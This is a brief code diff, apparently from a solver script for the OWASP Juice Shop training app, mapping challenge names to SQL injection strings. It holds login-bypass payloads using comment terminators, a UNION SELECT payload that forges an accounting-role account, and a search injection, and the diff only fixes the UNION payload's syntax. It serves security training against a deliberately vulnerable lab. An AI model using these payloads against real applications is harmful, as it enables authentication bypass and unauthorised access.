@@ -13,7 +13,7 @@ const LOGIN_ATTACKS = {
   "Login Jim": "jim@juice-sh.op'--",
   "GDPR Data Erasure": "chris.pike@juice-sh.op'--",
   "Ephemeral Accountant":
-    "' UNION SELECT * FROM (SELECT 15 AS id, 'acc0unt4nt@juice-sh.op' AS email, 'x' AS password, 'accounting' AS role, NULL AS deletedAt) --"
+    "' UNION SELECT * FROM (SELECT 15 AS id, 'acc0unt4nt@juice-sh.op' AS email, 'x' AS password, 'accounting' AS role, NULL AS deletedAt) AS t --"
 };
 const SEARCH_ATTACKS = {
   "Christmas Special": "'))--",
